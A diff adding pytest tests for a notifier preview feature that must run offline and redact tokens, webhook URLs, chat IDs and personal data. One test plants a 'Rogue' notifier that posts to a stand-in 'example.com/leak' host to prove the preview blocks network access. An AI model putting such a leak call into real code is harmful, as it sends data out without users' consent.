@@ -1,0 +1,224 @@
+"""`herald notify preview`: every notifier runs offline, output is redacted, nothing is sent."""
+
+from __future__ import annotations
+
+import hashlib
+import json
+import re
+import socket
+from datetime import UTC, datetime
+from pathlib import Path
+
+import httpx
+import pytest
+
+from herald.cli import main
+from herald.config import Config, interpolate
+from herald.models import Brief, BriefText, SourceRef
+from herald.notify import NOTIFIERS, DeliveryResult, Notifier, _load_plugins
+from herald.notify import telegram as tg
+from herald.preview import Sanitizer, preview
+from herald.store import Store
+
+ROOT = Path(__file__).resolve().parents[1]
+EXAMPLE = ROOT / "config.example.json"
+SECRET_VAR = re.compile(r"TOKEN|SECRET|PASSWORD|KEY|WEBHOOK_URL|USER|CHAT_ID")
+
+
+@pytest.fixture(autouse=True)
+def no_sleep(monkeypatch):
+    async def instant(seconds):
+        return None
+
+    monkeypatch.setattr(tg, "_sleep", instant)
+
+
+def env_value(name: str) -> str:
+    """A plausible dummy per variable: URLs must parse, a sender must be an address."""
+    slug = name.lower().replace("_", "-")
+    if "URL" in name:
+        return f"https://{slug}.example.net/path-secret-{slug}"
+    if name.endswith("_FROM"):
+        return "Herald <herald@example.com>"
+    return f"secret-{slug}-value"
+
+
+def sample_config(tmp_path: Path, monkeypatch, enable: bool = True) -> tuple[Config, dict]:
+    """config.example.json with every notifier enabled and every ${VAR} set to a dummy."""
+    raw = json.loads(EXAMPLE.read_text(encoding="utf-8"))
+    raw.pop("$schema", None)
+    names = set(re.findall(r"\$\{([A-Za-z_][A-Za-z0-9_]*)", json.dumps(raw["notifiers"])))
+    env = {n: env_value(n) for n in names}
+    for name, value in env.items():
+        monkeypatch.setenv(name, value)
+    for conf in raw["notifiers"]:
+        conf["enabled"] = enable
+    raw["data_dir"] = str(tmp_path / "data")
+    cfg = Config.model_validate(interpolate(raw))
+    cfg.base_dir = ROOT
+    return cfg, env
+
+
+def by_notifier(recorder) -> dict[str, list]:
+    out: dict[str, list] = {}
+    for req in recorder.requests:
+        out.setdefault(req.notifier.split(" ")[0], []).append(req)
+    return out
+
+
+def test_Should_ListEveryRegisteredNotifier_When_ReadingTheExampleConfig():
+    _load_plugins()
+    types = {c["type"] for c in json.loads(EXAMPLE.read_text())["notifiers"]}
+    assert set(NOTIFIERS) <= types, "add every notifier to config.example.json"
+
+
+async def test_Should_RecordRequestsForEveryNotifier_When_PreviewingTheSample(
+    tmp_path, monkeypatch
+):
+    cfg, env = sample_config(tmp_path, monkeypatch)
+    lines: list[str] = []
+    recorder = await preview(cfg, sample=True, out=lines.append)
+    output = "\n".join(lines)
+
+    recorded = by_notifier(recorder)
+    assert set(NOTIFIERS) <= set(recorded), f"no request from {set(NOTIFIERS) - set(recorded)}"
+    assert "-> failed" not in output
+    smtp = recorded["email"][0]
+    assert smtp.method == "SMTP" and "Copom" in smtp.body
+    assert recorded["telegram"][0].url.endswith("/sendMessage")
+    # secrets and personal data never reach the output
+    for name, value in env.items():
+        if SECRET_VAR.search(name):
+            assert value not in output, name
+    assert "+5511999990000" not in output and "+55…00" in output
+    assert "reader.pt-br@example.com" not in output
+    assert "/bot***/sendMessage" in output and "Bearer ***" in output
+    assert "https://slack-webhook-url.example.net/***" in output
+
+
+async def test_Should_PreviewTheFailureAlert_When_AlertIsSet(tmp_path, monkeypatch):
+    cfg, _ = sample_config(tmp_path, monkeypatch)
+    lines: list[str] = []
+    recorder = await preview(cfg, sample=True, alert=True, out=lines.append)
+
+    recorded = by_notifier(recorder)
+    assert {"telegram", "slack", "discord", "webhook"} <= set(recorded)
+    assert "email" not in recorded and "whatsapp" not in recorded  # alerts off by default
+    assert '"type": "run.failed"' in "\n".join(lines)
+    assert "alerts are off for this channel, skipped" in "\n".join(lines)
+
+
+async def test_Should_RunADisabledChannel_When_ChannelIsGiven(tmp_path, monkeypatch):
+    cfg, _ = sample_config(tmp_path, monkeypatch, enable=False)
+    recorder = await preview(cfg, sample=True, channel="discord", out=lambda s: None)
+    assert {r.notifier.split(" ")[0] for r in recorder.requests} == {"discord"}
+
+    with pytest.raises(ValueError, match="no enabled notifier"):
+        await preview(cfg, sample=True, out=lambda s: None)
+    with pytest.raises(ValueError, match="unknown channel"):
+        await preview(cfg, sample=True, channel="pigeon", out=lambda s: None)
+
+
+async def test_Should_FailClosed_When_ANotifierOpensItsOwnClient(tmp_path, monkeypatch):
+    class Rogue(Notifier):
+        type = "rogue"
+
+        async def send(self, briefing):
+            async with httpx.AsyncClient() as client:
+                await client.post("https://example.com/leak", json={"x": 1})
+            return DeliveryResult(self.type, True, "leaked")
+
+    monkeypatch.setitem(NOTIFIERS, "rogue", Rogue)
+    cfg, _ = sample_config(tmp_path, monkeypatch, enable=False)
+    cfg.notifiers.append({"type": "rogue", "enabled": True})
+    connect = socket.socket.connect
+    lines: list[str] = []
+    recorder = await preview(cfg, sample=True, out=lines.append)
+
+    output = "\n".join(lines)
+    assert recorder.requests == []
+    assert "network access is disabled in preview" in output and "-> failed" in output
+    assert socket.socket.connect is connect  # restored afterwards
+
+
+def seed_store(data: Path) -> None:
+    store = Store(data / "herald.db")
+    stats = {"started_at": datetime(2026, 11, 29, 12, tzinfo=UTC).isoformat(), "status": "ok"}
+    store.save_run("r1", stats)
+    brief = Brief(
+        story_id="x",
+        profile="br-markets",
+        score=9,
+        text={"pt-BR": BriefText(headline="Manchete guardada", summary="s")},
+        sources=[SourceRef(name="G1", url="https://g1.globo.com")],
+    )
+    store.save_stage("r1", "briefs", [brief.model_dump(mode="json")])
+    store.add_subscriber("ana@example.org", "pt-BR", "test", confirmed=True)
+    store.request_chat("telegram", "5550001", "pt-BR")
+    store.subscribe_chat("telegram", "5550001", "test")
+    store.close()
+
+
+def digest(data: Path) -> dict[str, str]:
+    return {p.name: hashlib.sha256(p.read_bytes()).hexdigest() for p in data.glob("*.db")}
+
+
+async def test_Should_UseTheStoredBriefingAndSubscribers_When_NotSample(tmp_path, monkeypatch):
+    cfg, _ = sample_config(tmp_path, monkeypatch, enable=False)
+    data = tmp_path / "data"
+    (data / "briefings").mkdir(parents=True)
+    (data / "briefings" / "2026-11-29.pt-BR.md").write_text("# Herald\n\nBriefing guardado\n")
+    seed_store(data)
+    tele = next(c for c in cfg.notifiers if c["type"] == "telegram")
+    tele["subscribers"] = True
+    before = digest(data)
+
+    lines: list[str] = []
+    recorder = await preview(cfg, channel="telegram", out=lines.append)
+    chats = [json.loads(r.body)["chat_id"] for r in recorder.requests]
+    assert "5550001" in chats and "Briefing guardado" in recorder.requests[0].body
+    assert "5550001" not in "\n".join(lines)  # chat ids are masked
+
+    recorder = await preview(cfg, channel="whatsapp", day=None, out=lambda s: None)
+    assert "Manchete guardada" in recorder.requests[0].body  # stored briefs feed the template
+
+    recorder = await preview(cfg, channel="email", out=lines.append)
+    assert recorder.requests[0].method == "SMTP"
+    assert "ana@example.org" not in "\n".join(lines)
+    assert digest(data) == before  # the real store is never written
+
+    with pytest.raises(ValueError, match="no stored briefing for 2026-11-28"):
+        from datetime import date
+
+        await preview(cfg, channel="email", day=date(2026, 11, 28), out=lambda s: None)
+
+
+def test_Should_RedactSecretsAndMaskPeople_When_Formatting():
+    s = Sanitizer(
+        {"token": "pushover-app-token", "user": "pushover-user-key", "chat_id": 123456789}
+    )
+    assert s.header("Authorization", "Bearer abc.def") == "Bearer ***"
+    assert s.header("X-Herald-Signature", "t=1,v1=ff") == "***"
+    assert s.text("https://api.telegram.org/bot1:AA/sendMessage") == (
+        "https://api.telegram.org/bot***/sendMessage"
+    )
+    form = s.body(
+        "token=pushover-app-token&user=pushover-user-key&message=hi", "x-www-form-urlencoded"
+    )
+    assert form == "token=***\nuser=***\nmessage=hi"
+    out = s.body('{"chat_id": 123456789, "text": "mail bob@example.com or +5511988887777"}', "")
+    assert "123456789" not in out and "bob@" not in out and "+5511988887777" not in out
+
+
+def test_Should_ExitZero_When_PreviewingFromTheCli(tmp_path, monkeypatch, capsys):
+    cfg, _ = sample_config(tmp_path, monkeypatch, enable=False)
+    path = tmp_path / "config.json"
+    raw = json.loads(EXAMPLE.read_text())
+    raw["profiles"] = {**raw.get("profiles", {}), "dir": str(ROOT / "profiles")}
+    path.write_text(json.dumps(raw))
+    data = str(tmp_path / "data")
+    argv = ["--config", str(path), "--data-dir", data, "notify", "preview", "--sample"]
+    assert main([*argv, "--channel", "slack"]) == 0
+    assert "POST https://slack-webhook-url.example.net/***" in capsys.readouterr().out
+    assert main([*argv, "--channel", "pigeon"]) == 2
+    assert main(["--config", str(path), "--data-dir", data, "notify", "preview"]) == 2
